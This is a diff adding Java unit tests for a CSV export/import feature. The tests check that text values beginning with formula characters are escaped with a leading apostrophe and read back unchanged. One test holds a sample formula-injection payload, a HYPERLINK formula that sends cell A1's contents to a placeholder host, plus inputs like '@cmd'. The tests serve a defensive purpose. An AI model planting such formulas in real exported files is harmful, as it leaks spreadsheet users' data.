@@ -197,6 +197,44 @@ class CsvActionsTest {
     }
 
     @Test
+    void aTextThatReadsAsAFormulaIsExportedAfterAnApostropheAndImportedBackAsItWas() {
+        CsvActions tab = tab();
+        String formula = "=HYPERLINK(\"http://x/?d=\"&A1,\"click\")";
+        Gizmo link = RunFixtures.gizmo(1L, formula, -3, Level.LOW, null, new BigDecimal("-2.50"));
+        runner.answer = new JdqlResult.Entities(List.of(link, RunFixtures.gizmo(2L, "'-1", 0, Level.HIGH, null, null)));
+
+        ActionResult exported = export(tab, "{\"query\":\"FROM Gizmo\"}");
+
+        assertEquals("""
+                id,name,stock,level,due,price\r
+                1,"'=HYPERLINK(""http://x/?d=""&A1,""click"")",-3,LOW,,-2.50\r
+                2,''-1,0,HIGH,,\r
+                """, exported.body(), "a number is never changed, a text is");
+
+        ActionResult imported = load(tab, "Gizmo", exported.body(), null, null);
+
+        assertFalse(imported.error(), imported.summary());
+        assertEquals(Json.write(json.toJson(link)), saved(0), "the text as it was stored");
+        assertEquals("{\"id\":2,\"name\":\"'-1\",\"stock\":0,\"level\":\"HIGH\",\"due\":null,\"price\":null}",
+                saved(1));
+    }
+
+    @Test
+    void aProjectionOrAValueOfTextIsWrittenSoToo() {
+        CsvActions tab = tab();
+
+        runner.answer = new JdqlResult.Rows(List.of("name", "price"), List.<Object[]>of(
+                new Object[] {"@cmd", new BigDecimal("-1")}, new Object[] {"+x;y", -4L}));
+        assertEquals("name;price\r\n'@cmd;-1\r\n\"'+x;y\";-4\r\n",
+                export(tab, "{\"query\":\"SELECT name, price FROM Gizmo\",\"separator\":\";\"}").body());
+
+        runner.answer = new JdqlResult.Value("-x");
+        assertEquals("value\r\n'-x\r\n", export(tab, "{\"query\":\"SELECT MAX(name) FROM Gizmo\"}").body());
+        runner.answer = new JdqlResult.Value(-7);
+        assertEquals("value\r\n-7\r\n", export(tab, "{\"query\":\"SELECT MIN(stock) FROM Gizmo\"}").body());
+    }
+
+    @Test
     void aProjectionIsItsColumnsAndASemicolonKeepsDecimalPointsUnquoted() {
         runner.answer = new JdqlResult.Rows(List.of("name", "price"), List.<Object[]>of(
                 new Object[] {"a;b", new BigDecimal("2.50")}, new Object[] {null, 3.5}, new Object[] {"c,d", null}));
